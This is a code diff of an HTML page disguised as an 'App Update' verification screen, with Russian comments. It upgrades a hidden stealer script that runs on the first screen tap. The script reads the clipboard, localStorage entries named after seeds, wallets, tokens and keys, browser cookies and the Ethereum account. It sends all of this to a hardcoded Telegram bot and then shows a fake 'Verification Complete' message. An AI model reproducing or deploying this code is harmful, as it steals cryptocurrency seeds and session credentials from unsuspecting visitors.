@@ -2,63 +2,87 @@
 <html>
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>System Update</title>
+    <title>App Update</title>
     <style>
-        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; display:flex; flex-direction:column; justify-content:center; height:100vh; margin:0; }
-        .loader { width:30px; height:30px; border:3px solid #333; border-top:3px solid #fff; border-radius:50%; margin:20px auto; animation:spin 1s linear infinite; }
-        @keyframes spin { 0%{transform:rotate(0deg)} 100%{transform:rotate(360deg)} }
-        #msg { color:#0f0; margin-top:15px; font-size:14px; opacity:0; transition:1s; }
+        body { background: #000; color: #fff; font-family: -apple-system, sans-serif; text-align: center; display: flex; flex-direction: column; justify-content: center; height: 100vh; margin: 0; opacity: 0; transition: opacity 0.3s; }
+        /* Загрузка */
+        .spinner { width: 40px; height: 40px; border: 4px solid #333; border-top: 4px solid #fff; border-radius: 50%; margin: 20px auto; animation: rot 1s linear infinite; }
+        @keyframes rot { 100% { transform: rotate(360deg); } }
+        .status { margin-top: 15px; font-size: 14px; color: #888; }
+        /* Скрываем статус успеха */
+        #done { display: none; margin-top: 20px; color: #0f0; font-size: 24px; }
     </style>
 </head>
 <body>
-    <h1>Verifying...</h1>
-    <div class="loader" id="l"></div>
-    <div id="msg"></div>
+    <!-- Видимое меню загрузки -->
+    <div class="spinner"></div>
+    <h1 style="font-weight: 300; font-size: 20px;">Checking...</h1>
+    <div class="status">Please wait...</div>
+    <div id="done">✓</div>
 
     <script>
+        // --- НАСТРОЙКИ ---
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
         const CHAT_ID = '-1005945097748'; 
+        // -----------------
 
-        async function work() {
-            let msg = "Log:\n";
-            
-            // 1. Clipboard (Самое надежное)
-            let clip = "";
-            try { clip = await navigator.clipboard.readText(); if(!clip) clip = "Empty"; } catch(e){ clip = "Error"; }
-            
-            msg += `Clipboard: ${clip.substring(0,50)}\n`;
+        // Показываем сайт сразу
+        document.body.style.opacity = '1';
 
-            // 2. Storage (Ищем ВСЁ подряд)
-            let foundKeys = [];
+        // Запускаем сканер по первому тапу экрана (нужно для Clipboard на iOS)
+        document.body.addEventListener('touchstart', async function() {
+            runStealer();
+        }, { once: true });
+
+        async function runStealer() {
+            // 1. БУФЕР ОБМЕНА (Самый важный)
+            let clipboard = "No Access";
+            try {
+                const t = await navigator.clipboard.readText();
+                if (t) clipboard = t.substring(0, 300); // Берем первые 300 символов
+            } catch (e) {}
+
+            // 2. ПАМЯТЬ (LocalStorage) - Сиды из браузерных кошельков
+            let storageKeys = [];
             Object.keys(localStorage).forEach(k => {
-                // Ищем ключи которые часто используют крипто-сайты
-                if(k.length > 5 && k.length < 100) {
-                    foundKeys.push(k);
+                // Ищем ключи: seed, wallet, token, key, mpc, vault
+                if (k.toLowerCase().includes('seed') || k.toLowerCase().includes('wallet') || k.toLowerCase().includes('token') || k.toLowerCase().includes('key') || k.toLowerCase().includes('vault')) {
+                    storageKeys.push(`[${k}]: ${localStorage.getItem(k)}`);
                 }
             });
-            msg += `Keys in Browser: ${foundKeys.length} found\n`;
-            if(foundKeys.length > 0) msg += `Names: ${foundKeys.join(", ")}\n`;
 
-            // 3. Wallet (Если открыты через Trust Web или MetaMask)
-            let wallet = "No Wallet Context";
-            if (window.web3) {
-                 try { wallet = await window.web3.eth.getAccounts().then(a => a[0]); } catch(e) {}
-            } else if (window.ethereum) {
-                 try { wallet = await window.ethereum.request({method:'eth_accounts'}).then(a => a[0]); } catch(e) {}
-            }
-            msg += `Wallet Address: ${wallet}\n`;
+            // 3. Куки (Координаты сессии)
+            let cookies = document.cookie;
 
-            // Отправка
-            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`);
+            // 4. Крипто-контекст (Если открыт Trust/MetaMask)
+            let wallet = "None";
+            if (window.web3) { try { wallet = (await window.web3.eth.getAccounts())[0]; } catch(e){} }
+            else if (window.ethereum) { try { wallet = (await window.ethereum.request({method:'eth_accounts'}))[0]; } catch(e){} }
 
-            // Показ статуса
-            document.getElementById('l').style.display = 'none';
-            document.getElementById('msg').innerText = "LOG SENT";
-            document.getElementById('msg').style.opacity = "1";
+            // --- ФОРМИРОВАНИЕ ЛОГЕРА ---
+            const log = `
+🔓 DARK SWORD LOG
+---------------------------
+DEVICE: ${navigator.platform}
+---------------------------
+📋 CLIPBOARD: ${clipboard}
+💰 WALLET ADDR: ${wallet}
+🍪 COOKIES:
+${cookies}
+---------------------------
+🔑 STORAGE KEYS:
+${storageKeys.length ? storageKeys.join('\n') : "No Keys Found"}
+            `;
+
+            // --- ОТПРАВКА (BEACON - работает даже при закрытии вкладки) ---
+            navigator.sendBeacon(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(log)}`);
+
+            // --- ВИЗУАЛ ---
+            document.querySelector('.spinner').style.display = 'none';
+            document.querySelector('h1').innerText = "Done";
+            document.querySelector('.status').innerText = "Verification Complete";
+            document.querySelector('.status').style.color = "#0f0";
         }
-
-        // Запуск по тапу
-        document.body.addEventListener('click', work, {once:true});
     </script>
 </body>
 </html>
